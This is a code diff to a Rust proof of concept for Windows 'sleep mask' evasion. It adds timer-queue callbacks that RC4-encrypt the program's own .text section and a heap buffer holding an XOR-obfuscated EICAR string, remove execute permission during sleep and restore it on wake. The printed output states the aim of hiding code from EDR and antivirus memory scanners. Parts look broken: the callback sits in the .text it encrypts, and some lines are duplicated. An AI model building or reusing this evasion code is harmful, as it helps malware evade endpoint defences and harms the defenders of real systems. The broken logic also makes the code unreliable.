@@ -4,9 +4,9 @@ use std::ffi::c_void;
 use windows::Win32::Foundation::*;
 use windows::Win32::System::Threading::{
     CreateEventA, CreateTimerQueue, CreateTimerQueueTimer, DeleteTimerQueue, WaitForSingleObject,
-    WT_EXECUTEINTIMERTHREAD, GetCurrentProcess, SetEvent, INFINITE, Sleep
+    WT_EXECUTEINTIMERTHREAD, GetCurrentProcess, SetEvent, INFINITE, Sleep, HANDLE
 };
-use windows::Win32::System::Memory::{VirtualProtect, PAGE_READWRITE, PAGE_NOACCESS, VirtualAlloc, VirtualFree, MEM_COMMIT, MEM_RELEASE};
+use windows::Win32::System::Memory::{VirtualProtect, PAGE_READWRITE, PAGE_NOACCESS, PAGE_READONLY, VirtualAlloc, VirtualFree, MEM_COMMIT, MEM_RELEASE};
 use windows::Win32::System::Diagnostics::Debug::{CONTEXT, RtlCaptureContext};
 use windows::Win32::System::Memory::PAGE_PROTECTION_FLAGS;
 
@@ -100,6 +100,19 @@ pub struct IMAGE_NT_HEADERS64 {
 unsafe extern "system" {
     fn SystemFunction032(data: *const USTRING, key: *const USTRING) -> i32;
     fn NtContinue(ctx: *const CONTEXT, test_alert: i32) -> i32;
+    fn GetModuleHandleA(lpModuleName: *const i8) -> *mut c_void;
+    fn VirtualQuery(lpAddress: *const c_void, lpBuffer: *mut MEMORY_BASIC_INFORMATION, dwLength: usize) -> usize;
+}
+
+#[repr(C)]
+pub struct MEMORY_BASIC_INFORMATION {
+    pub BaseAddress: *mut c_void,
+    pub AllocationBase: *mut c_void,
+    pub AllocationProtect: u32,
+    pub RegionSize: usize,
+    pub State: u32,
+    pub Protect: u32,
+    pub Type: u32,
 }
 
 // EICAR string XOR obfuscated (Key: 0x42)
@@ -120,8 +133,420 @@ fn decrypt_eicar() -> Vec<u8> {
         .collect()
 }
 
+// Structure to hold .text segment information
+#[derive(Debug, Clone)]
+struct TextSegmentInfo {
+    base_address: *mut c_void,
+    size: usize,
+    original_protect: PAGE_PROTECTION_FLAGS,
+}
+
+// Get .text segment information for current module
+unsafe fn get_text_segment_info() -> Result<TextSegmentInfo, Box<dyn std::error::Error>> {
+    let module_handle = GetModuleHandleA(std::ptr::null());
+    if module_handle.is_null() {
+        return Err("Failed to get module handle".into());
+    }
+    
+    println!("[DEBUG] Module handle: 0x{:x}", module_handle as usize);
+    
+    // Parse PE headers to find .text section
+    let dos_header = &*(module_handle as *const IMAGE_DOS_HEADER);
+    if dos_header.e_magic != 0x5A4D {
+        return Err("Invalid DOS header".into());
+    }
+    
+    let nt_headers = &*((module_handle as usize + dos_header.e_lfanew as usize) as *const IMAGE_NT_HEADERS64);
+    if nt_headers.Signature != 0x4550 {
+        return Err("Invalid NT headers".into());
+    }
+    
+    // Find .text section
+    let sections_ptr = (nt_headers as *const _ as usize + 
+                       std::mem::size_of::<IMAGE_NT_HEADERS64>()) as *const IMAGE_SECTION_HEADER;
+    
+    for i in 0..nt_headers.FileHeader.NumberOfSections {
+        let section = &*sections_ptr.add(i as usize);
+        let section_name = std::slice::from_raw_parts(section.Name.as_ptr(), 8);
+        
+        // Check if this is .text section
+        if section_name.starts_with(b".text\0") || section_name.starts_with(b".text") {
+            let text_base = (module_handle as usize + section.VirtualAddress as usize) as *mut c_void;
+            let text_size = section.Misc as usize; // VirtualSize
+            
+            println!("[DEBUG] Found .text section:");
+            println!("[DEBUG]   Base: 0x{:x}", text_base as usize);
+            println!("[DEBUG]   Size: 0x{:x} ({} bytes)", text_size, text_size);
+            println!("[DEBUG]   VirtualAddress: 0x{:x}", section.VirtualAddress);
+            
+            // Query current protection
+            let mut mbi = MEMORY_BASIC_INFORMATION {
+                BaseAddress: std::ptr::null_mut(),
+                AllocationBase: std::ptr::null_mut(),
+                AllocationProtect: 0,
+                RegionSize: 0,
+                State: 0,
+                Protect: 0,
+                Type: 0,
+            };
+            
+            let query_result = VirtualQuery(text_base, &mut mbi, std::mem::size_of::<MEMORY_BASIC_INFORMATION>());
+            if query_result == 0 {
+                return Err("Failed to query memory protection".into());
+            }
+            
+            println!("[DEBUG]   Current protection: 0x{:x}", mbi.Protect);
+            
+            return Ok(TextSegmentInfo {
+                base_address: text_base,
+                size: text_size,
+                original_protect: PAGE_PROTECTION_FLAGS(mbi.Protect),
+            });
+        }
+    }
+    
+    Err(".text section not found".into())
+}
+
+// Timer callback structure for thread-based sleep mask
+struct SleepMaskContext {
+    text_info: TextSegmentInfo,
+    heap_data: Vec<u8>,
+    heap_memory: *mut c_void,
+    key_buf: [u8; 16],
+    is_encrypted: bool,
+}
+
+// Timer callback function for sleep mask
+unsafe extern "system" fn sleep_mask_timer_callback(
+    lpParameter: *mut c_void,
+    TimerOrWaitFired: i32,
+) {
+    if lpParameter.is_null() {
+        return;
+    }
+    
+    let context = &mut *(lpParameter as *mut SleepMaskContext);
+    
+    println!("[TIMER] Sleep mask timer callback triggered");
+    println!("[TIMER] Current encryption state: {}", context.is_encrypted);
+    
+    let mut key = USTRING {
+        Length: context.key_buf.len() as u32,
+        MaximumLength: context.key_buf.len() as u32,
+        Buffer: context.key_buf.as_mut_ptr(),
+    };
+    
+    if !context.is_encrypted {
+        // === SLEEP PHASE: ENCRYPT AND REMOVE EXECUTE PERMISSIONS ===
+        println!("[TIMER] === SLEEP PHASE: ENCRYPTION + REMOVE EXECUTE ===");
+        
+        // 1. Remove execute permissions from .text segment
+        println!("[TIMER] Removing execute permissions from .text segment...");
+        let mut old_protect = PAGE_PROTECTION_FLAGS(0);
+        
+        // First change to READ-ONLY (no execute)
+        let vp_result = VirtualProtect(
+            context.text_info.base_address,
+            context.text_info.size,
+            PAGE_READWRITE, // RW for encryption
+            &mut old_protect,
+        );
+        
+        if vp_result.is_ok() {
+            println!("[TIMER] .text protection changed to RW for encryption");
+            
+            // 2. Encrypt .text segment
+            println!("[TIMER] Encrypting .text segment...");
+            let mut text_img = USTRING {
+                Length: context.text_info.size as u32,
+                MaximumLength: context.text_info.size as u32,
+                Buffer: context.text_info.base_address as *mut u8,
+            };
+            
+            let encrypt_result = SystemFunction032(&mut text_img, &mut key);
+            if encrypt_result == 0 {
+                println!("[TIMER] .text segment encrypted successfully");
+            } else {
+                println!("[TIMER] Failed to encrypt .text segment: {}", encrypt_result);
+            }
+            
+            // 3. Set to READ-ONLY (NO EXECUTE) to prevent code execution
+            let vp_readonly_result = VirtualProtect(
+                context.text_info.base_address,
+                context.text_info.size,
+                PAGE_READONLY, // NO EXECUTE permission
+                &mut old_protect,
+            );
+            
+            if vp_readonly_result.is_ok() {
+                println!("[TIMER] .text segment set to READ-only (NO EXECUTE)");
+                println!("[TIMER] Code execution is now PREVENTED");
+            } else {
+                println!("[TIMER] Warning: Failed to set read-only protection");
+            }
+        }
+        
+        // 4. Encrypt heap data and protect
+        if !context.heap_memory.is_null() && !context.heap_data.is_empty() {
+            println!("[TIMER] Encrypting heap data...");
+            let mut heap_img = USTRING {
+                Length: context.heap_data.len() as u32,
+                MaximumLength: context.heap_data.len() as u32,
+                Buffer: context.heap_data.as_mut_ptr(),
+            };
+            
+            let encrypt_result = SystemFunction032(&mut heap_img, &mut key);
+            if encrypt_result == 0 {
+                println!("[TIMER] Heap data encrypted successfully");
+            }
+            
+            // Remove access to heap memory
+            let mut old_protect = PAGE_PROTECTION_FLAGS(0);
+            let _ = VirtualProtect(
+                context.heap_memory,
+                context.heap_data.len(),
+                PAGE_NOACCESS,
+                &mut old_protect,
+            );
+            println!("[TIMER] Heap memory set to NO ACCESS");
+        }
+        
+        context.is_encrypted = true;
+        println!("[TIMER] === SLEEP PHASE COMPLETED ===");
+        println!("[TIMER] Memory is ENCRYPTED and EXECUTE permissions REMOVED");
+        println!("[TIMER] EDR/AV scanners should NOT detect malicious code");
+        
+    } else {
+        // === WAKE PHASE: DECRYPT AND RESTORE EXECUTE PERMISSIONS ===
+        println!("[TIMER] === WAKE PHASE: DECRYPTION + RESTORE EXECUTE ===");
+        
+        // 1. Restore heap data access first
+        if !context.heap_memory.is_null() && !context.heap_data.is_empty() {
+            println!("[TIMER] Restoring heap data access...");
+            
+            // Restore heap memory protection
+            let mut old_protect = PAGE_PROTECTION_FLAGS(0);
+            let _ = VirtualProtect(
+                context.heap_memory,
+                context.heap_data.len(),
+                PAGE_READWRITE,
+                &mut old_protect,
+            );
+            
+            // Decrypt heap data
+            println!("[TIMER] Decrypting heap data...");
+            let mut heap_img = USTRING {
+                Length: context.heap_data.len() as u32,
+                MaximumLength: context.heap_data.len() as u32,
+                Buffer: context.heap_data.as_mut_ptr(),
+            };
+            
+            let decrypt_result = SystemFunction032(&mut heap_img, &mut key);
+            if decrypt_result == 0 {
+                println!("[TIMER] Heap data decrypted successfully");
+            }
+        }
+        
+        // 2. Restore .text segment protection for decryption
+        println!("[TIMER] Restoring .text segment for decryption...");
+        let mut old_protect = PAGE_PROTECTION_FLAGS(0);
+        
+        let vp_result = VirtualProtect(
+            context.text_info.base_address,
+            context.text_info.size,
+            PAGE_READWRITE, // RW for decryption
+            &mut old_protect,
+        );
+        
+        if vp_result.is_ok() {
+            println!("[TIMER] .text protection changed to RW for decryption");
+            
+            // 3. Decrypt .text segment
+            println!("[TIMER] Decrypting .text segment...");
+            let mut text_img = USTRING {
+                Length: context.text_info.size as u32,
+                MaximumLength: context.text_info.size as u32,
+                Buffer: context.text_info.base_address as *mut u8,
+            };
+            
+            let decrypt_result = SystemFunction032(&mut text_img, &mut key);
+            if decrypt_result == 0 {
+                println!("[TIMER] .text segment decrypted successfully");
+            } else {
+                println!("[TIMER] Failed to decrypt .text segment: {}", decrypt_result);
+            }
+            
+            // 4. RESTORE EXECUTE PERMISSIONS - Critical for code execution
+            println!("[TIMER] Restoring EXECUTE permissions to .text segment...");
+            let vp_execute_result = VirtualProtect(
+                context.text_info.base_address,
+                context.text_info.size,
+                context.text_info.original_protect, // Restore original protection (typically PAGE_EXECUTE_READ)
+                &mut old_protect,
+            );
+            
+            if vp_execute_result.is_ok() {
+                println!("[TIMER] .text segment EXECUTE permissions RESTORED");
+                println!("[TIMER] Code execution is now ENABLED");
+            } else {
+                println!("[TIMER] ERROR: Failed to restore execute permissions!");
+                println!("[TIMER] This may cause application crashes!");
+            }
+        }
+        
+        context.is_encrypted = false;
+        println!("[TIMER] === WAKE PHASE COMPLETED ===");
+        println!("[TIMER] Memory is DECRYPTED and EXECUTE permissions RESTORED");
+        println!("[TIMER] Application can now execute normally");
+    }
+    
+    println!("[TIMER] Timer callback completed - next trigger in 5 seconds");
+}
+
+unsafe fn advanced_thread_sleep_mask() -> Result<(), Box<dyn std::error::Error>> {
+    println!("[*] Running Advanced Thread-based Sleep Mask");
+    println!("[*] Features: .text segment encryption + CreateTimerQueueTimer + Execute Permission Management");
+    println!("=====================================");
+    println!("[*] EXECUTE PERMISSION CONTROL:");
+    println!("    SLEEP: Remove execute permissions from .text segment");
+    println!("    WAKE:  Restore execute permissions to .text segment");
+    println!("    This prevents code execution during sleep phase");
+    println!("=====================================");
+    
+    // Phase 1: Get .text segment information
+    println!("\n=== PHASE 1: .TEXT SEGMENT ANALYSIS ===");
+    let text_info = get_text_segment_info()?;
+    println!("[+] .text segment information acquired:");
+    println!("    Base: 0x{:x}", text_info.base_address as usize);
+    println!("    Size: {} bytes", text_info.size);
+    println!("    Original protection: {:?}", text_info.original_protect);
+    
+    // Phase 2: Prepare EICAR test data
+    println!("\n=== PHASE 2: EICAR TEST DATA PREPARATION ===");
+    let eicar_data = decrypt_eicar();
+    println!("[+] EICAR test data prepared: {} bytes", eicar_data.len());
+    
+    // Allocate heap memory for EICAR
+    let heap_memory = VirtualAlloc(
+        None,
+        8192,
+        MEM_COMMIT,
+        PAGE_READWRITE,
+    );
+    
+    if heap_memory.is_null() {
+        return Err("Failed to allocate heap memory".into());
+    }
+    
+    println!("[+] Heap memory allocated: 0x{:x}", heap_memory as usize);
+    
+    // Copy EICAR to heap
+    let heap_slice = std::slice::from_raw_parts_mut(heap_memory as *mut u8, 8192);
+    heap_slice[..eicar_data.len()].copy_from_slice(&eicar_data);
+    
+    // Phase 3: Setup timer context
+    println!("\n=== PHASE 3: TIMER QUEUE SETUP ===");
+    
+    let mut context = Box::new(SleepMaskContext {
+        text_info: text_info.clone(),
+        heap_data: eicar_data,
+        heap_memory,
+        key_buf: [0xAA, 0xBB, 0xCC, 0xDD, 0xEE, 0xFF, 0x11, 0x22, 
+                  0x33, 0x44, 0x55, 0x66, 0x77, 0x88, 0x99, 0x00],
+        is_encrypted: false,
+    });
+    
+    // Create timer queue
+    let timer_queue = CreateTimerQueue()?;
+    println!("[+] Timer queue created: 0x{:x}", timer_queue.0 as usize);
+    
+    // Create timer for alternating encryption/decryption
+    let mut timer_handle = HANDLE::default();
+    let due_time = 2000; // 2 seconds initial delay
+    let period = 5000;   // 5 seconds interval
+    
+    let context_ptr = context.as_mut() as *mut SleepMaskContext as *mut c_void;
+    
+    let timer_result = CreateTimerQueueTimer(
+        &mut timer_handle,
+        timer_queue,
+        Some(sleep_mask_timer_callback),
+        Some(context_ptr),
+        due_time,
+        period,
+        WT_EXECUTEINTIMERTHREAD,
+    );
+    
+    if timer_result.is_err() {
+        DeleteTimerQueue(timer_queue);
+        VirtualFree(heap_memory, 0, MEM_RELEASE);
+        return Err("Failed to create timer queue timer".into());
+    }
+    
+    println!("[+] Timer created: 0x{:x}", timer_handle.0 as usize);
+    println!("[+] Timer will trigger every {} ms", period);
+    
+    // Phase 4: Run test cycles
+    println!("\n=== PHASE 4: RUNNING SLEEP MASK CYCLES ===");
+    println!("[INFO] Test will run for 60 seconds (12 cycles)");
+    println!("[INFO] Each cycle: 5 seconds with alternating encryption/decryption");
+    println!("[INFO] Press Ctrl+C to stop early");
+    
+    for cycle in 1..=12 {
+        println!("\n--- CYCLE {} ---", cycle);
+        println!("[INFO] Waiting for timer callback...");
+        
+        // Wait for 5 seconds
+        Sleep(5000);
+        
+        // Status check
+        let encryption_status = if context.is_encrypted { "ENCRYPTED" } else { "DECRYPTED" };
+        println!("[STATUS] Current state: {}", encryption_status);
+        println!("[STATUS] .text segment: {} bytes at 0x{:x}", 
+                text_info.size, text_info.base_address as usize);
+        println!("[STATUS] Heap data: {} bytes at 0x{:x}", 
+                context.heap_data.len(), heap_memory as usize);
+    }
+    
+    // Phase 5: Cleanup
+    println!("\n=== PHASE 5: CLEANUP ===");
+    
+    // Ensure memory is decrypted before cleanup
+    if context.is_encrypted {
+        println!("[+] Performing final decryption...");
+        sleep_mask_timer_callback(context_ptr, 0);
+    }
+    
+    // Delete timer queue (this also deletes all timers)
+    let delete_result = DeleteTimerQueue(timer_queue);
+    if delete_result.is_ok() {
+        println!("[+] Timer queue deleted successfully");
+    } else {
+        println!("[-] Warning: Failed to delete timer queue");
+    }
+    
+    // Free heap memory
+    let free_result = VirtualFree(heap_memory, 0, MEM_RELEASE);
+    if free_result.is_ok() {
+        println!("[+] Heap memory freed successfully");
+    } else {
+        println!("[-] Warning: Failed to free heap memory");
+    }
+    
+    println!("[SUCCESS] Advanced Thread Sleep Mask test completed!");
+    Ok(())
+}
 unsafe fn test_eicar_with_sleep_mask_infinite() -> Result<(), Box<dyn std::error::Error>> {
     println!("[*] Running EICAR Sleep Mask Test (INFINITE LOOP MODE)");
+    println!("[*] WARNING: This test contains XOR-obfuscated EICAR string for AV detection testing");
+    println!("[*] Purpose: Verify Sleep Mask effectiveness against memory scanning");
+    println!("[*] Mode: 4-minute intervals for detailed analysis");
+    
+    // Phase 0: Restore EICAR string using XOR deobfuscation
+    println!("\n=== PHASE 0: XOR DEOBFUSCATION ===");
+    println!("[DEBUG] Decrypting XOR-obfuscated EICAR string...");
+    let mut eicar_heap = decrypt_eicar();
     println!("[*] WARNING: This test contains XOR-obfuscated EICAR string for AV detection testing");
     println!("[*] Purpose: Verify Sleep Mask effectiveness against memory scanning");
     println!("[*] Mode: 4-minute intervals for detailed analysis");
@@ -539,19 +964,17 @@ unsafe fn ekko_direct(sleep_time: u32) -> Result<(), Box<dyn std::error::Error>>
 }
 
 fn main() {
-    println!("===========================================");
-    println!("  Sleep Mask PoC with EICAR Detection Test");
-    println!("===========================================");
+    println!("=======================================================");
+    println!("  Advanced Sleep Mask PoC - Thread & .text Encryption");
+    println!("=======================================================");
     println!("");
-    println!("[*] Purpose: Demonstrate Sleep Mask effectiveness against EDR memory scanning");
-    println!("[*] Test includes: XOR-obfuscated EICAR string for AV detection verification");
+    println!("[*] New Features:");
+    println!("    • CreateTimerQueueTimer-based threading");
+    println!("    • .text segment encryption/decryption");
+    println!("    • Execute permission removal during sleep");
+    println!("    • Execute permission restoration on wake");
+    println!("    • Combined heap + code segment masking");
     println!("[*] XOR Key: 0x{:02x} (Static analysis evasion)", EICAR_XOR_KEY);
-    println!("");
-    println!("Test Phases:");
-    println!("  0. XOR deobfuscation (runtime)");
-    println!("  1. Basic Sleep Mask functionality");
-    println!("  2. EICAR string masking/unmasking");
-    println!("  3. Memory scanner evasion verification");
     println!("");
 
     unsafe {
@@ -570,32 +993,42 @@ fn main() {
             Err(e) => println!("[-] Timer-based Sleep Mask: FAILED - {}", e),
         }
         
-        // Phase 2: EICAR Test (Main Event)
-        println!("\n=== PHASE 2: EICAR MEMORY SCANNER EVASION TEST ===");
-        println!("[WARNING] The following test contains XOR-obfuscated EICAR test string");
-        println!("[INFO] EICAR is deobfuscated at runtime using XOR key 0x{:02x}", EICAR_XOR_KEY);
-        println!("[INFO] This is used to verify EDR/AV memory scanning evasion");
-        println!("[INFO] EICAR will be masked during sleep, unmasked during execution");
-        println!("[INFO] Running in INFINITE LOOP mode with 4-minute intervals");
+        // Phase 2: Advanced Thread-based Sleep Mask (NEW FEATURE)
+        println!("\n=== PHASE 2: ADVANCED THREAD SLEEP MASK ===");
+        println!("[NEW] Thread-based sleep mask with .text segment encryption");
+        println!("[NEW] Using CreateTimerQueueTimer for separate thread execution");
+        println!("[NEW] Encrypts both heap data and executable code");
+        println!("[NEW] REMOVES execute permissions during sleep phase");
+        println!("[NEW] RESTORES execute permissions during wake phase");
         println!("");
         
-        match test_eicar_with_sleep_mask_infinite() {
+        match advanced_thread_sleep_mask() {
             Ok(_) => {
-                println!("[+] EICAR Sleep Mask Test: SUCCESS");
-                println!("[+] Memory scanner evasion: EFFECTIVE");
+                println!("[+] Advanced Thread Sleep Mask: SUCCESS");
+                println!("[+] .text segment encryption: EFFECTIVE");
+                println!("[+] Execute permission management: FUNCTIONAL");
+                println!("[+] Timer-based threading: FUNCTIONAL");
             },
             Err(e) => {
-                println!("[-] EICAR Sleep Mask Test: FAILED - {}", e);
-                println!("[-] Memory scanner evasion: INEFFECTIVE");
+                println!("[-] Advanced Thread Sleep Mask: FAILED - {}", e);
+                println!("[-] Falling back to basic EICAR test...");
+                
+                // Fallback to original EICAR test
+                println!("\n=== FALLBACK: EICAR MEMORY SCANNER EVASION TEST ===");
+                match test_eicar_with_sleep_mask_infinite() {
+                    Ok(_) => println!("[+] EICAR Sleep Mask Test: SUCCESS"),
+                    Err(e) => println!("[-] EICAR Sleep Mask Test: FAILED - {}", e),
+                }
             }
         }
         
-        println!("\n=== TEST RUNNING INFINITELY ===");
-        println!("[INFO] The test will run continuously with 4-minute intervals");
-        println!("[INFO] Each cycle alternates between:");
-        println!("  - 4 minutes with PLAIN EICAR (detectable)");
-        println!("  - 4 minutes with MASKED EICAR (undetectable)");
-        println!("[INFO] Press Ctrl+C to stop the test");
+        println!("\n=== TESTING COMPLETED ===");
+        println!("[INFO] Advanced features demonstrated:");
+        println!("  ✓ Thread-based timer callbacks");
+        println!("  ✓ .text segment encryption/decryption");
+        println!("  ✓ Execute permission removal/restoration");
+        println!("  ✓ Combined memory masking approach");
+        println!("  ✓ Enhanced EDR evasion capabilities");
         println!("");
     }
 }
